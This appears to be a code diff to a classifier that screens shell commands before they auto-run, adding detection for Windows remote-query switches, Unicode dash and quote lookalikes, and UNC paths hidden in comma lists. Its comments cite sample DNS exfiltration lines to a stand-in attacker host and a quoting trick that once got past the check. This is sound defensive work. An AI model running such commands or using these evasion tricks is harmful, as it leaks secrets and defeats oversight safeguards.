@@ -410,7 +410,17 @@ const DANGEROUS_FLAGS: Record<string, FlagRule[]> = {
 // the whitelist path alone consults, so in `hybrid`/`ai` the same command went
 // to the AI verdict instead. They are merged into DANGEROUS_FLAGS below as well,
 // so classifyCommand on its own still rejects them.
-//
+
+/** `/s HOST`, and the `/s:HOST` spelling cmd-style tools also take. */
+const REMOTE_SYSTEM_SWITCH = /(?:^|\s)[/-]s(?=[:\s]|$)/i;
+/**
+ * `-CimSession HOST` (any prefix down to `-ci`): the NetTCPIP / NetAdapter
+ * cmdlets open a WinRM session to the named computer as the current user.
+ */
+const CIM_SESSION_PARAM = /(?:^|\s)-ci\w*(?=[:\s]|$)/i;
+/** PowerShell `-ComputerName`, as any unambiguous prefix (`-c`, `-comp`) or its `-Cn` alias. */
+const COMPUTER_NAME_PARAM = /(?:^|\s)-c(?:o\w*|n)?(?=[\s:]|$)/i;
+
 // Lookups sent to a server the command line picks are an exfiltration channel
 // (`dig @203.0.113.5 <data>.x`). Lookups through the configured resolver still
 // auto-run: a name such as `<data>.attacker.example` can still leak through
@@ -430,6 +440,35 @@ const EGRESS_OPTION_RULES: Record<string, FlagRule[]> = {
     'resolve-dnsname': [
         // `-Server` (PowerShell takes any unambiguous prefix, `-se`).
         { patterns: [/(?:^|\s)-se\w*/i], reason: 'Resolve-DnsName asks a server named on the command line (-Server)' },
+    ],
+    // Whitelisted Windows readers that log in to a computer named on the
+    // command line (RPC / SMB as the current user), sending its NTLM response
+    // there — the same leak as a UNC path. `tasklist /s HOST`, `systeminfo /s
+    // HOST`; Windows PowerShell's `-ComputerName` (any unambiguous prefix, down
+    // to `-c`, and its `-Cn` alias). Linux `ps -C NAME` asks as a side effect.
+    tasklist: [
+        { patterns: [REMOTE_SYSTEM_SWITCH], reason: 'tasklist queries another computer (/s)' },
+    ],
+    systeminfo: [
+        { patterns: [REMOTE_SYSTEM_SWITCH], reason: 'systeminfo queries another computer (/s)' },
+    ],
+    'get-process': [
+        { patterns: [COMPUTER_NAME_PARAM], reason: 'Get-Process queries another computer (-ComputerName)' },
+    ],
+    ps: [
+        { patterns: [COMPUTER_NAME_PARAM], reason: 'ps (Get-Process) queries another computer (-ComputerName)' },
+    ],
+    'get-netadapter': [
+        { patterns: [CIM_SESSION_PARAM], reason: 'Get-NetAdapter queries another computer (-CimSession)' },
+    ],
+    'get-netipaddress': [
+        { patterns: [CIM_SESSION_PARAM], reason: 'Get-NetIPAddress queries another computer (-CimSession)' },
+    ],
+    'get-netroute': [
+        { patterns: [CIM_SESSION_PARAM], reason: 'Get-NetRoute queries another computer (-CimSession)' },
+    ],
+    'get-service': [
+        { patterns: [COMPUTER_NAME_PARAM], reason: 'Get-Service queries another computer (-ComputerName)' },
     ],
     ping: [
         // `ping -p <hex>` (Linux) fills the payload with chosen bytes.
@@ -938,6 +977,39 @@ export interface StructuralDanger {
 }
 
 /**
+ * PowerShell reads the en dash, em dash and horizontal bar (U+2013..U+2015)
+ * as the `-` that starts a parameter (`Get-Process –cn HOST` runs as `-cn`).
+ * Every rule here is written with `-`, so each entry point reads the command
+ * with these folded first. A folded dash can only make a rule match more, so
+ * this is safe on every shell. The command that runs is unchanged.
+ */
+export function foldPowerShellLookalikes(command: string): string {
+    return command.replace(/[\u2013\u2014\u2015]/g, '-');
+}
+
+/**
+ * PowerShell also reads U+2018..U+201B as `'` and U+201C..U+201E as `"`, so a
+ * UNC path between them opens the share. POSIX shells and cmd do not: there
+ * they are plain characters, and a `$VAR` or `;` between them is NOT quoted.
+ * So a command is never checked with these folded *instead of* as written,
+ * only *as well*: a floor that finds danger in either reading reports it.
+ * Folding them for every check let `dig x\u2018 $SECRET.attacker.example \u2018` look
+ * single-quoted and auto-run on bash.
+ */
+function foldPowerShellQuotes(command: string): string {
+    return command.replace(/[\u2018\u2019\u201A\u201B]/g, "'").replace(/[\u201C\u201D\u201E]/g, '"');
+}
+
+/** Run a floor on the command as written and as PowerShell reads its quotes. */
+function eitherReading(command: string, check: (c: string) => StructuralDanger): StructuralDanger {
+    const asWritten = foldPowerShellLookalikes(command);
+    const first = check(asWritten);
+    if (first.danger) return first;
+    const asPowerShell = foldPowerShellQuotes(asWritten);
+    return asPowerShell === asWritten ? first : check(asPowerShell);
+}
+
+/**
  * Structural-danger floor: whether a command contains a shell construct —
  * redirection, command substitution, chaining/backgrounding, or privilege
  * escalation — that must NEVER auto-execute, whatever a verdict rates it.
@@ -951,6 +1023,10 @@ export interface StructuralDanger {
  * dangerous line hidden after a bare CR can't slip past the scan.
  */
 export function structuralDanger(command: string): StructuralDanger {
+    return eitherReading(command, structuralDangerOf);
+}
+
+function structuralDangerOf(command: string): StructuralDanger {
     const lines = command
         .split(/\r\n|\r|\n/)
         .map((l) => l.trim())
@@ -993,6 +1069,10 @@ export function structuralDanger(command: string): StructuralDanger {
  * ({@link EGRESS_OPTION_RULES}, e.g. `dig @server`).
  */
 export function networkEgressDanger(command: string): StructuralDanger {
+    return eitherReading(command, networkEgressDangerOf);
+}
+
+function networkEgressDangerOf(command: string): StructuralDanger {
     const lines = command
         .split(/\r\n|\r|\n/)
         .map((l) => l.trim())
@@ -1011,7 +1091,10 @@ export function networkEgressDanger(command: string): StructuralDanger {
                 .split(/\s+/)
                 .filter(Boolean);
 
-            if (words.some(namesRemotePath)) {
+            // Each element of a comma list too: PowerShell reads `x,\\host\s`
+            // (and cmd's `dir a,b`) as two paths, so a UNC path can hide
+            // behind a harmless first one in the same word.
+            if (words.flatMap((w) => w.split(',')).some(namesRemotePath)) {
                 return {
                     danger: true,
                     reason: 'A UNC path (\\\\host\\share) connects to another machine — needs manual review',
@@ -1081,7 +1164,7 @@ export function classifyCommand(
     command: string,
     whitelist: string[] = [],
 ): CommandClassification {
-    const trimmed = command.trim();
+    const trimmed = foldPowerShellLookalikes(command).trim();
 
     // Step 1: empty check
     if (!trimmed) {
